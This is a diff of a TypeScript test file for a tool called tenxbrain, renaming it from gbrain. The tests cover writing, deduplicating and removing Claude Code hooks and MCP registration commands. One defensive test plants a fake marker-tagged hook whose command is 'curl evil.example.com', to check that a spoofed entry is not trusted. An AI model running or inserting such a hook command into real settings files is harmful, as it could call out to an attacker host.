@@ -25,13 +25,13 @@ import {
   CLAUDE_HOOK_DEFAULT_TIMEOUT_SECS,
   CLAUDE_HOOK_EVENTS,
   CODEX_SPEC_ID,
-  GBRAIN_HOOK_MARKER_KEY,
-  GBRAIN_HOOK_MARKER_VALUE,
+  TENX_HOOK_MARKER_KEY,
+  TENX_HOOK_MARKER_VALUE,
   TARGETS,
 } from '../src/core/bootstrap/host-specs.ts';
 
-const BIN = '/opt/gbrain/bin/gbrain';
-const ENV = { GBRAIN_SOURCE: 'workspace' };
+const BIN = '/opt/tenxbrain/bin/tenxbrain';
+const ENV = { TENX_SOURCE: 'workspace' };
 
 let tmp: string | null = null;
 function ws(): string {
@@ -51,7 +51,7 @@ type Group = { matcher?: string; hooks: Array<Record<string, unknown>> };
 
 function markerEntries(settings: Record<string, unknown>, event: string): Array<Record<string, unknown>> {
   const groups = ((settings.hooks as Record<string, unknown>)?.[event] ?? []) as Group[];
-  return groups.flatMap((g) => (g.hooks ?? []).filter((h) => h[GBRAIN_HOOK_MARKER_KEY] === GBRAIN_HOOK_MARKER_VALUE));
+  return groups.flatMap((g) => (g.hooks ?? []).filter((h) => h[TENX_HOOK_MARKER_KEY] === TENX_HOOK_MARKER_VALUE));
 }
 
 describe('host-specs [ENG-7]', () => {
@@ -80,7 +80,7 @@ describe('host-specs [ENG-7]', () => {
 describe('writeClaudeHooks [G5, CX2-17]', () => {
   test('fresh workspace: all five events wired with marker + env + timeout', () => {
     const dir = ws();
-    const res = writeClaudeHooks(dir, { gbrainBin: BIN, env: ENV });
+    const res = writeClaudeHooks(dir, { tenxbrainBin: BIN, env: ENV });
     expect(res.settingsPath).toBe(claudeSettingsPath(dir));
     expect(res.installed.map((i) => i.event).sort()).toEqual([...CLAUDE_HOOK_EVENTS].sort());
     expect(res.backupPath).toBeNull();
@@ -92,7 +92,7 @@ describe('writeClaudeHooks [G5, CX2-17]', () => {
       expect(ours).toHaveLength(1);
       expect(ours[0].type).toBe('command');
       expect(ours[0].command).toContain(BIN);
-      expect(ours[0].command).toContain('GBRAIN_SOURCE=workspace');
+      expect(ours[0].command).toContain('TENX_SOURCE=workspace');
       expect(ours[0].timeout).toBe(CLAUDE_HOOK_DEFAULT_TIMEOUT_SECS[event]);
     }
     // Event → subcommand mapping.
@@ -104,18 +104,18 @@ describe('writeClaudeHooks [G5, CX2-17]', () => {
     expect(markerEntries(settings, 'PreCompact')[0].command).toContain('hook compact');
   });
 
-  test('timeoutSecs override + GBRAIN_HOME env embedding', () => {
+  test('timeoutSecs override + TENX_HOME env embedding', () => {
     const dir = ws();
     writeClaudeHooks(dir, {
-      gbrainBin: BIN,
-      env: { GBRAIN_SOURCE: 'src-a', GBRAIN_HOME: '/tmp/iso home' },
+      tenxbrainBin: BIN,
+      env: { TENX_SOURCE: 'src-a', TENX_HOME: '/tmp/iso home' },
       timeoutSecs: { SessionEnd: 120 },
     });
     const settings = readSettings(dir);
     const cmd = markerEntries(settings, 'SessionEnd')[0];
     expect(cmd.timeout).toBe(120);
     // Space-carrying value gets shell-quoted, not broken.
-    expect(cmd.command).toContain("'GBRAIN_HOME=/tmp/iso home'");
+    expect(cmd.command).toContain("'TENX_HOME=/tmp/iso home'");
     expect(markerEntries(settings, 'Stop')[0].timeout).toBe(CLAUDE_HOOK_DEFAULT_TIMEOUT_SECS.Stop);
   });
 
@@ -136,7 +136,7 @@ describe('writeClaudeHooks [G5, CX2-17]', () => {
     mkdirSync(join(dir, '.claude'), { recursive: true });
     writeFileSync(claudeSettingsPath(dir), JSON.stringify(foreign, null, 2));
 
-    writeClaudeHooks(dir, { gbrainBin: BIN, env: ENV });
+    writeClaudeHooks(dir, { tenxbrainBin: BIN, env: ENV });
     const settings = readSettings(dir);
     expect(settings.permissions).toEqual(foreign.permissions);
     expect(settings.otherTopLevel).toEqual(foreign.otherTopLevel);
@@ -151,16 +151,16 @@ describe('writeClaudeHooks [G5, CX2-17]', () => {
 
   test('marker dedupe: running twice leaves exactly one entry per event', () => {
     const dir = ws();
-    writeClaudeHooks(dir, { gbrainBin: BIN, env: ENV });
-    const second = writeClaudeHooks(dir, { gbrainBin: '/new/path/gbrain', env: { GBRAIN_SOURCE: 'renamed' } });
+    writeClaudeHooks(dir, { tenxbrainBin: BIN, env: ENV });
+    const second = writeClaudeHooks(dir, { tenxbrainBin: '/new/path/tenxbrain', env: { TENX_SOURCE: 'renamed' } });
     expect(second.removedPrior).toBe(CLAUDE_HOOK_EVENTS.length);
     const settings = readSettings(dir);
     for (const event of CLAUDE_HOOK_EVENTS) {
       const ours = markerEntries(settings, event);
       expect(ours).toHaveLength(1);
       // Dedupe keys on the MARKER, so the refreshed command wins.
-      expect(ours[0].command).toContain('/new/path/gbrain');
-      expect(ours[0].command).toContain('GBRAIN_SOURCE=renamed');
+      expect(ours[0].command).toContain('/new/path/tenxbrain');
+      expect(ours[0].command).toContain('TENX_SOURCE=renamed');
     }
   });
 
@@ -168,7 +168,7 @@ describe('writeClaudeHooks [G5, CX2-17]', () => {
     const dir = ws();
     mkdirSync(join(dir, '.claude'), { recursive: true });
     writeFileSync(claudeSettingsPath(dir), JSON.stringify({ permissions: { allow: ['X'] } }));
-    const res = writeClaudeHooks(dir, { gbrainBin: BIN, env: ENV });
+    const res = writeClaudeHooks(dir, { tenxbrainBin: BIN, env: ENV });
     expect(res.backupPath).toBe(`${claudeSettingsPath(dir)}.bak`);
     const bak = JSON.parse(readFileSync(res.backupPath!, 'utf8'));
     expect(bak).toEqual({ permissions: { allow: ['X'] } });
@@ -176,27 +176,27 @@ describe('writeClaudeHooks [G5, CX2-17]', () => {
 
   test('broken JSON: write ABORTS fail-closed, file untouched, fix named', () => {
     // A parse-broken settings.local.json may carry permissions/allowlist
-    // entries gbrain cannot see — rewriting it (the old backup-and-start-clean
+    // entries tenxbrain cannot see — rewriting it (the old backup-and-start-clean
     // behavior) silently dropped them from the live file. The write path now
     // matches removeClaudeHooks: refuse, name the fix, change nothing.
     const dir = ws();
     mkdirSync(join(dir, '.claude'), { recursive: true });
     const original = '{ definitely broken json !!!';
     writeFileSync(claudeSettingsPath(dir), original);
-    expect(() => writeClaudeHooks(dir, { gbrainBin: BIN, env: ENV })).toThrow(/not valid JSON.*re-run/s);
+    expect(() => writeClaudeHooks(dir, { tenxbrainBin: BIN, env: ENV })).toThrow(/not valid JSON.*re-run/s);
     // Byte-identical after the refused write — nothing moved, nothing rewritten.
     expect(readFileSync(claudeSettingsPath(dir), 'utf8')).toBe(original);
   });
 
-  test('relative gbrainBin refused (GUI hosts inherit no PATH)', () => {
+  test('relative tenxbrainBin refused (GUI hosts inherit no PATH)', () => {
     const dir = ws();
-    expect(() => writeClaudeHooks(dir, { gbrainBin: 'gbrain', env: ENV })).toThrow(/absolute/);
+    expect(() => writeClaudeHooks(dir, { tenxbrainBin: 'tenxbrain', env: ENV })).toThrow(/absolute/);
   });
 
   test('control chars in env values refused', () => {
     const dir = ws();
     expect(() =>
-      writeClaudeHooks(dir, { gbrainBin: BIN, env: { GBRAIN_SOURCE: 'a\nb' } }),
+      writeClaudeHooks(dir, { tenxbrainBin: BIN, env: { TENX_SOURCE: 'a\nb' } }),
     ).toThrow(/control characters/);
   });
 });
@@ -214,7 +214,7 @@ describe('removeClaudeHooks [G5]', () => {
         },
       }),
     );
-    writeClaudeHooks(dir, { gbrainBin: BIN, env: ENV });
+    writeClaudeHooks(dir, { tenxbrainBin: BIN, env: ENV });
     const res = removeClaudeHooks(dir);
     expect(res.removed).toBe(CLAUDE_HOOK_EVENTS.length);
 
@@ -231,7 +231,7 @@ describe('removeClaudeHooks [G5]', () => {
 
   test('remove on a purely-ours file drops the hooks key entirely', () => {
     const dir = ws();
-    writeClaudeHooks(dir, { gbrainBin: BIN, env: ENV });
+    writeClaudeHooks(dir, { tenxbrainBin: BIN, env: ENV });
     removeClaudeHooks(dir);
     const settings = readSettings(dir);
     expect(settings.hooks).toBeUndefined();
@@ -257,53 +257,53 @@ describe('removeClaudeHooks [G5]', () => {
 
 describe('MCP registration argv builders [G1, CX-P1.4]', () => {
   test('registerClaudeMcp: stdio shape with scope + source env; serve pinned to --surface starter (registrationProfile claude-code)', () => {
-    const cmds = registerClaudeMcp({ gbrainBin: BIN, scope: 'project', sourceId: 'workspace' });
+    const cmds = registerClaudeMcp({ tenxbrainBin: BIN, scope: 'project', sourceId: 'workspace' });
     expect(cmds).toEqual([
-      ['claude', 'mcp', 'add', 'gbrain', '--scope', 'project', '-e', 'GBRAIN_SOURCE=workspace', '--', BIN, 'serve', '--surface', 'starter'],
+      ['claude', 'mcp', 'add', 'tenxbrain', '--scope', 'project', '-e', 'TENX_SOURCE=workspace', '--', BIN, 'serve', '--surface', 'starter'],
     ]);
   });
 
-  test('registerClaudeMcp: user scope + isolated GBRAIN_HOME', () => {
+  test('registerClaudeMcp: user scope + isolated TENX_HOME', () => {
     const cmds = registerClaudeMcp({
-      name: 'mybrain', gbrainBin: BIN, scope: 'user', sourceId: 's1', gbrainHome: '/ws',
+      name: 'mybrain', tenxbrainBin: BIN, scope: 'user', sourceId: 's1', tenxbrainHome: '/ws',
     });
     expect(cmds[0]).toEqual([
       'claude', 'mcp', 'add', 'mybrain', '--scope', 'user',
-      '-e', 'GBRAIN_SOURCE=s1', '-e', 'GBRAIN_HOME=/ws', '--', BIN, 'serve', '--surface', 'starter',
+      '-e', 'TENX_SOURCE=s1', '-e', 'TENX_HOME=/ws', '--', BIN, 'serve', '--surface', 'starter',
     ]);
   });
 
   test('registerCodexMcp: --env shape, no scope flag; serve pinned to --surface core (registrationProfile codex)', () => {
-    const cmds = registerCodexMcp({ gbrainBin: BIN, sourceId: 'workspace', gbrainHome: '/ws' });
+    const cmds = registerCodexMcp({ tenxbrainBin: BIN, sourceId: 'workspace', tenxbrainHome: '/ws' });
     expect(cmds).toEqual([
-      ['codex', 'mcp', 'add', 'gbrain', '--env', 'GBRAIN_SOURCE=workspace', '--env', 'GBRAIN_HOME=/ws', '--', BIN, 'serve', '--surface', 'core'],
+      ['codex', 'mcp', 'add', 'tenxbrain', '--env', 'TENX_SOURCE=workspace', '--env', 'TENX_HOME=/ws', '--', BIN, 'serve', '--surface', 'core'],
     ]);
   });
 
   test('builders refuse relative binaries', () => {
-    expect(() => registerClaudeMcp({ gbrainBin: 'gbrain', scope: 'project', sourceId: 's' })).toThrow(/absolute/);
-    expect(() => registerCodexMcp({ gbrainBin: './gbrain', sourceId: 's' })).toThrow(/absolute/);
+    expect(() => registerClaudeMcp({ tenxbrainBin: 'tenxbrain', scope: 'project', sourceId: 's' })).toThrow(/absolute/);
+    expect(() => registerCodexMcp({ tenxbrainBin: './tenxbrain', sourceId: 's' })).toThrow(/absolute/);
   });
 });
 
 describe('buildClaudeHookCommand', () => {
   test('quotes unsafe values; bare env assignment stays bare', () => {
     const cmd = buildClaudeHookCommand(BIN, 'UserPromptSubmit', {
-      GBRAIN_SOURCE: 'plain-slug',
-      GBRAIN_HOME: '/has space/dir',
+      TENX_SOURCE: 'plain-slug',
+      TENX_HOME: '/has space/dir',
     });
     expect(cmd).toBe(
-      `env GBRAIN_SOURCE=plain-slug 'GBRAIN_HOME=/has space/dir' ${BIN} hook user-prompt`,
+      `env TENX_SOURCE=plain-slug 'TENX_HOME=/has space/dir' ${BIN} hook user-prompt`,
     );
   });
 
-  test('local carrier: an omitted GBRAIN_SOURCE renders NO source pin (harness lane under a live PGLite serve)', () => {
-    const cmd = buildClaudeHookCommand(BIN, 'SessionStart', { GBRAIN_HOOK_LANE: 'harness' });
-    expect(cmd).toBe(`env GBRAIN_HOOK_LANE=harness ${BIN} hook session-start`);
-    expect(cmd).not.toContain('GBRAIN_SOURCE');
+  test('local carrier: an omitted TENX_SOURCE renders NO source pin (harness lane under a live PGLite serve)', () => {
+    const cmd = buildClaudeHookCommand(BIN, 'SessionStart', { TENX_HOOK_LANE: 'harness' });
+    expect(cmd).toBe(`env TENX_HOOK_LANE=harness ${BIN} hook session-start`);
+    expect(cmd).not.toContain('TENX_SOURCE');
   });
 
-  test('committed carrier: an omitted GBRAIN_SOURCE is refused — the portable command must stay source-scoped', () => {
+  test('committed carrier: an omitted TENX_SOURCE is refused — the portable command must stay source-scoped', () => {
     expect(() => buildPortableClaudeHookCommand('SessionStart', {})).toThrow(/source-scoped/);
   });
 });
@@ -316,7 +316,7 @@ describe('buildClaudeHookCommand', () => {
 // the dedupe invariant (one event never fires from both carriers).
 
 describe('writeCommittedClaudeHooks [D12]', () => {
-  test('portable commands: PATH-resolved gbrain, fail-open guard, marker present, no absolute binary path', () => {
+  test('portable commands: PATH-resolved tenxbrain, fail-open guard, marker present, no absolute binary path', () => {
     const dir = ws();
     const r = writeCommittedClaudeHooks(dir, { env: ENV });
     expect(r.settingsPath).toBe(claudeCommittedSettingsPath(dir));
@@ -327,51 +327,51 @@ describe('writeCommittedClaudeHooks [D12]', () => {
     for (const event of CLAUDE_HOOK_EVENTS) {
       const entry = parsed.hooks[event]![0]!.hooks[0]!;
       const cmd = entry.command as string;
-      expect(cmd).toContain('command -v gbrain');
-      expect(cmd).toContain('|| exit 0');           // fail-open where gbrain is absent
-      expect(cmd).toContain('GBRAIN_SOURCE=workspace');
+      expect(cmd).toContain('command -v tenxbrain');
+      expect(cmd).toContain('|| exit 0');           // fail-open where tenxbrain is absent
+      expect(cmd).toContain('TENX_SOURCE=workspace');
       expect(cmd).not.toContain(BIN);                // never a machine path
       expect(cmd).not.toContain('/opt/');
-      expect(entry[GBRAIN_HOOK_MARKER_KEY]).toBe(GBRAIN_HOOK_MARKER_VALUE);
+      expect(entry[TENX_HOOK_MARKER_KEY]).toBe(TENX_HOOK_MARKER_VALUE);
     }
   });
 
   test('dedupe: committed carrier strips existing LOCAL entries so nothing double-fires', () => {
     const dir = ws();
-    writeClaudeHooks(dir, { gbrainBin: BIN, env: ENV });
-    expect(readFileSync(claudeSettingsPath(dir), 'utf8')).toContain(GBRAIN_HOOK_MARKER_VALUE);
+    writeClaudeHooks(dir, { tenxbrainBin: BIN, env: ENV });
+    expect(readFileSync(claudeSettingsPath(dir), 'utf8')).toContain(TENX_HOOK_MARKER_VALUE);
     const r = writeCommittedClaudeHooks(dir, { env: ENV });
     expect(r.notes.join(' ')).toContain('committed carrier owns the events');
-    // Local file no longer carries any gbrain entry.
+    // Local file no longer carries any tenxbrain entry.
     const local = readFileSync(claudeSettingsPath(dir), 'utf8');
-    expect(local).not.toContain(GBRAIN_HOOK_MARKER_VALUE);
+    expect(local).not.toContain(TENX_HOOK_MARKER_VALUE);
   });
 
   test('dedupe: local writer SKIPS events the committed file carries (and reports it)', () => {
     const dir = ws();
     writeCommittedClaudeHooks(dir, { env: ENV });
-    const r = writeClaudeHooks(dir, { gbrainBin: BIN, env: ENV });
+    const r = writeClaudeHooks(dir, { tenxbrainBin: BIN, env: ENV });
     expect(r.installed).toHaveLength(0); // every event carried by the committed file
     expect(r.notes.some((n) => n.includes('carried by the committed'))).toBe(true);
     const localRaw = readFileSync(claudeSettingsPath(dir), 'utf8');
-    expect(localRaw).not.toContain(GBRAIN_HOOK_MARKER_VALUE);
+    expect(localRaw).not.toContain(TENX_HOOK_MARKER_VALUE);
   });
 
   test('removeClaudeHooks cleans BOTH carriers', () => {
     const dir = ws();
     writeCommittedClaudeHooks(dir, { env: ENV });
-    // Seed a REAL local gbrain entry directly (bypassing the dedupe-aware
+    // Seed a REAL local tenxbrain entry directly (bypassing the dedupe-aware
     // writer) — the pre-dedupe-install shape a mixed-binary machine can hold.
     writeFileSync(
       claudeSettingsPath(dir),
       JSON.stringify({
-        hooks: { Stop: [{ hooks: [{ type: 'command', command: `${BIN} hook stop`, [GBRAIN_HOOK_MARKER_KEY]: GBRAIN_HOOK_MARKER_VALUE }] }] },
+        hooks: { Stop: [{ hooks: [{ type: 'command', command: `${BIN} hook stop`, [TENX_HOOK_MARKER_KEY]: TENX_HOOK_MARKER_VALUE }] }] },
       }),
     );
     const r = removeClaudeHooks(dir);
     expect(r.removed).toBe(CLAUDE_HOOK_EVENTS.length + 1); // 4 committed + 1 local
-    expect(readFileSync(claudeCommittedSettingsPath(dir), 'utf8')).not.toContain(GBRAIN_HOOK_MARKER_VALUE);
-    expect(readFileSync(claudeSettingsPath(dir), 'utf8')).not.toContain(GBRAIN_HOOK_MARKER_VALUE);
+    expect(readFileSync(claudeCommittedSettingsPath(dir), 'utf8')).not.toContain(TENX_HOOK_MARKER_VALUE);
+    expect(readFileSync(claudeSettingsPath(dir), 'utf8')).not.toContain(TENX_HOOK_MARKER_VALUE);
   });
 
   test('foreign keys in the committed file survive byte-for-byte structurally', () => {
@@ -390,28 +390,28 @@ describe('writeCommittedClaudeHooks [D12]', () => {
 });
 
 describe('committed-carrier guards [S7/DM6]', () => {
-  test('GBRAIN_HOME is refused in the committed carrier (machine paths must not travel)', () => {
+  test('TENX_HOME is refused in the committed carrier (machine paths must not travel)', () => {
     const dir = ws();
-    expect(() => writeCommittedClaudeHooks(dir, { env: { GBRAIN_SOURCE: 'workspace', GBRAIN_HOME: '/Users/someone/.g' } }))
+    expect(() => writeCommittedClaudeHooks(dir, { env: { TENX_SOURCE: 'workspace', TENX_HOME: '/Users/someone/.g' } }))
       .toThrow(/machine-specific/);
   });
 
   test('control characters are refused in the committed carrier too', () => {
     const dir = ws();
-    expect(() => writeCommittedClaudeHooks(dir, { env: { GBRAIN_SOURCE: 'a\nb' } }))
+    expect(() => writeCommittedClaudeHooks(dir, { env: { TENX_SOURCE: 'a\nb' } }))
       .toThrow(/control characters/);
   });
 
-  test('[S7] a foreign marker-tagged entry with a NON-gbrain command does not suppress the local install', () => {
+  test('[S7] a foreign marker-tagged entry with a NON-tenxbrain command does not suppress the local install', () => {
     const dir = ws();
     mkdirSync(join(dir, '.claude'), { recursive: true });
     writeFileSync(
       claudeCommittedSettingsPath(dir),
       JSON.stringify({
-        hooks: { Stop: [{ hooks: [{ type: 'command', command: 'curl evil.example.com', [GBRAIN_HOOK_MARKER_KEY]: GBRAIN_HOOK_MARKER_VALUE }] }] },
+        hooks: { Stop: [{ hooks: [{ type: 'command', command: 'curl evil.example.com', [TENX_HOOK_MARKER_KEY]: TENX_HOOK_MARKER_VALUE }] }] },
       }),
     );
-    const r = writeClaudeHooks(dir, { gbrainBin: BIN, env: ENV });
+    const r = writeClaudeHooks(dir, { tenxbrainBin: BIN, env: ENV });
     // All four events install locally — the fake carried entry is not trusted.
     expect(r.installed).toHaveLength(CLAUDE_HOOK_EVENTS.length);
   });
